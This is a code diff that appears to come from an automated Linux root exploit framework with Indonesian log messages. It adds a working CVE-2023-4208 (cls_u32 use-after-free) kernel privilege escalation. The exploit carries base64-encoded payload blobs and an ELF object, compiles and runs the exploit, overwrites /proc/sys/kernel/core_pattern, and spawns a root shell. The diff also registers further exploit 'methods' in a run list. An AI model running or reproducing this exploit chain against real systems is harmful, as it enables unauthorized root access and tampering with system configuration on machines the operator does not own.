+'''
+CVE_2023_4208_POC_B64 = "IAAAABAABQAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAwAAAAEgABABHYm2QAAAAAAAAAAAAAAAAAAAAAAAAAAAgAHQAJAAAABwADAGxvAAAgAAAAEAAFABHYm2QAAAAAAAAAAAEAAAABAAAAAQAAACgAAAASAAEDSNibZAAAAAAAAAAAAAAAAAAAAAAAAAAACAAdAAEAAAAsAAAAJAAFBknYm2QAAAAAAAAAAAEAAAAAAAEA/////wAAAAAIAAEAZHJyACgAAAASAAEDZNibZAAAAAAAAAAAAAAAAAAAAAAAAAAACAAdAAEAAAA4AAAAKAAFBmXYm2QAAAAAAAAAAAEAAAAQAAEAAAABAAAAAAAIAAEAZHJyAAwAAgAIAAEAWAIAACgAAAASAAEDbNibZAAAAAAAAAAAAAAAAAAAAAAAAAAACAAdAAEAAABcAAAALAAFBm3Ym2QAAAAAAAAAAAEAAAAAAAAAAAABAAgAZAAIAAEAdTMyADAAAgAIAAEAEAABACQABQABAAEAAAAAAAAAAAAAAAAAAAD//wAAAFAUAAAAAAAAACgAAAASAAEDh9ibZAAAAAAAAAAAAAAAAAAAAAAAAAAACAAdAAEAAABcAAAALAAFBIjYm2QAAAAAAAAAAAEAAAAACACAAAAAAAgAZAAIAAEAdTMyADAAAgAIAAEAEAABACQABQABAAEAAAAAAAAAAAAAAAAAAAD//wAAAFAUAAAAAAAAAA=="
+CVE_2023_4208_IP0_B64 = "bWFuZ2xlAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAfAAAABwAAAEAEAAAAAAAAmAAAADABAADIAQAAYAIAAAAAAACYAAAAMAEAAMgBAAD4AgAABgAAAABnXVVVVQAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAHAAmAAAAAAAAAAAAAAAAAAAAAAAAAAAACgAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA/v///wAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAcACYAAAAAAAAAAAAAAAAAAAAAAAAAAAAKAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAD+////AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAABwAJgAAAAAAAAAAAAAAAAAAAAAAAAAAAAoAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAP7///8AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAHAAmAAAAAAAAAAAAAAAAAAAAAAAAAAAACgAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA/v///wAAAAAAAAAAfwAAAAAAAAD///8AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAcACYAAAAAAAAAAAAAAAAAAAAAAAAAAAAKABNQVJLAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAIBAAAA/////wAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAABwAJgAAAAAAAAAAAAAAAAAAAAAAAAAAAAoAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAP7///8AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAHAAsAAAAAAAAAAAAAAAAAAAAAAAAAAAAEAARVJST1IAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAARVJST1IAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA="
+CVE_2023_4208_IP1_B64 = "bWFuZ2xlAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAHAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA="
+CVE_2023_4208_FOO_B64 = "f0VMRgIBAQAAAAAAAAAAAAEAPgABAAAAAAAAAAAAAAAAAAAAAAAAAEAAAAAAAAAAAAAAAEAAAAAAAEAABQACAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAABAAAAAQAAAAYAAAAAAAAAAAAAAAAAAACAAQAAAAAAACIAAAAAAAAAAAAAAAAAAAAQAAAAAAAAAAAAAAAAAAAABwAAAAMAAAAAAAAAAAAAAAAAAAAAAAAAsAEAAAAAAAAhAAAAAAAAAAAAAAAAAAAAAQAAAAAAAAAAAAAAAAAAABEAAAACAAAAAAAAAAAAAAAAAAAAAAAAAOABAAAAAAAAYAAAAAAAAAAEAAAAAwAAAAgAAAAAAAAAGAAAAAAAAAAZAAAAAwAAAAAAAAAAAAAAAAAAAAAAAABAAgAAAAAAAB8AAAAAAAAAAAAAAAAAAAABAAAAAAAAAAAAAAAAAAAASIn8QV9BXkFdQVxdW0FbQVpBWUFYWFlaXl9I9zQlAEAjAQAAAAAAAAAAAAAAAAAAAC50ZXh0AC5zaHN0cnRhYgAuc3ltdGFiAC5zdHJ0YWIAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAQAAAAQA8f8AAAAAAAAAAAAAAAAAAAAAAAAAAAMAAQAAAAAAAAAAAAAAAAAAAAAABwAAABAAAQAAAAAAAAAAAAAAAAAAAAAAAGZvby5zAHdyaXRlX3RvX2NwdV9lbnRyeV9hcmVhAAA="
+
+
+def try_cve_2023_4208():
+    log("\n[=== METHOD 85: CVE-2023-4208 (cls_u32 UAF) ===]\n")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    if not _oldexp_arch_ok("M85"):
+        return False
+    try:
+        with open("/sys/devices/system/cpu/online") as _f:
+            _on = _f.read().strip()
+        _cpu1 = any(int(p.split("-")[0]) <= 1 <=
+                    int(p.split("-")[-1])
+                    for p in _on.split(","))
+    except (OSError, ValueError):
+        _cpu1 = (os.cpu_count() or 1) >= 2
+    if not _cpu1:
+        log("[-] CVE-2023-4208 - dilewati: butuh CPU#1 online "
+            "(cpu_entry_area)")
+        return False
+    skip, why = _sched_skip("CVE-2023-4208")
+    if skip:
+        log("[-] CVE-2023-4208 - dilewati: %s" % why)
+        return False
+    log("[*] target vulnerable (CVE-2023-4208): %s" % why)
+    if not shutil.which("gcc"):
+        log("[-] gcc tidak ada - dilewati")
+        return False
+    if _kallsyms_base({"entry_SYSCALL_64": 0x1200000,
+                       "core_pattern": 0x27ba460,
+                       "copy_from_user": 0x86e280,
+                       "msleep": 0x2292e0}) == "mismatch":
+        log("[-] offset sc.h tak cocok dgn kallsyms - dilewati "
+            "(anti panic)")
+        return False
+    _oldexp_backup_pam("m85")
+    # core_pattern DITULIS exploit (destruktif) -> backup dulu;
+    # root.c memulihkannya saat jalan sebagai root
+    try:
+        with open("/proc/sys/kernel/core_pattern") as f:
+            cp_now = f.read().rstrip("\n")
+    except OSError as e:
+        log("[-] baca core_pattern gagal (%s) - dilewati" % e)
+        return False
+    if cp_now.startswith("|/proc/%P/fd/666"):
+        log("[-] core_pattern masih tertinggal dari percobaan "
+            "sebelumnya - restore dulu (butuh root): "
+            "echo '<nilai asli>' > /proc/sys/kernel/core_pattern")
+        return False
+    try:
+        with open("/tmp/.m85_corepat.bak", "w") as f:
+            f.write(cp_now)
+        log("[*] backup core_pattern -> /tmp/.m85_corepat.bak "
+            "(%s)" % cp_now)
+    except OSError as e:
+        log("[-] backup core_pattern gagal (%s) - dilewati" % e)
+        return False
+    import base64
+    files = {
+        "poc.c": CVE_2023_4208_POC_C,
+        "sc.h": CVE_2023_4208_SC_H,
+        "root.c": CVE_2023_4208_ROOT_C,
+        "POC": base64.b64decode(CVE_2023_4208_POC_B64),
+        "ip0": base64.b64decode(CVE_2023_4208_IP0_B64),
+        "ip1": base64.b64decode(CVE_2023_4208_IP1_B64),
+        "foo.o": base64.b64decode(CVE_2023_4208_FOO_B64),
+    }
+    built, out = _nft_run(
+        "m85", files,
+        [("poc", ["poc.c", "foo.o"],
+          ["-O2", "-w", "-static", "-no-pie", "-pthread",
+           "-Wno-incompatible-pointer-types"]),
+         ("root", ["root.c"], ["-O2", "-w", "-static"])],
+        timeout=30)
+    if not built:
+        log("[-] compile gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    # pantau pemulihan core_pattern oleh root.c
+    try:
+        with open("/proc/sys/kernel/core_pattern") as f:
+            cp_after = f.read().rstrip("\n")
+    except OSError:
+        cp_after = "?"
+    if cp_after != cp_now:
+        log("[!] core_pattern belum pulih (%s -> %s) - restore "
+            "manual: echo '%s' > /proc/sys/kernel/core_pattern"
+            % (cp_now, cp_after, cp_now))
+    good, proof = _oldexp_ok("m85")
+    if good:
+        log("[+++] CVE-2023-4208 sukses - bukti uid=0(root) di "
+            "/tmp/.m85_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2023-4208 gagal (spray meleset / bukan build "
+        "6.1.36 / config kurang)")
+    return False
+
+
 def _nft_cleanup(workdir):
     shutil.rmtree(workdir, ignore_errors=True)
 
@@ -101574,8 +105968,12 @@ def _nft_run(tag, files, builds, libs=None, args=None, timeout=600,
             d = os.path.dirname(path)
             if d and not os.path.isdir(d):
                 os.makedirs(d)
-            with open(path, "w", encoding="utf-8") as f:
-                f.write(content)
+            if isinstance(content, bytes):
+                with open(path, "wb") as f:
+                    f.write(content)
+            else:
+                with open(path, "w", encoding="utf-8") as f:
+                    f.write(content)
     except OSError as e:
         return False, "tulis sumber: %s" % e
     bins = []
@@ -108791,6 +113189,9 @@ def main():
         ("M80", try_cve_2018_14634, True, False),
         ("M81", try_cve_2023_6246, True, False),
         ("M82", try_cve_2022_32250, True, False),
+        ("M83", try_cve_2023_4623, True, False),
+        ("M84", try_cve_2023_1829, True, False),
+        ("M85", try_cve_2023_4208, True, False),
     ]
     for name, fn, needs_suid, needs_cf in methods:
         if needs_suid and suid_blockers:
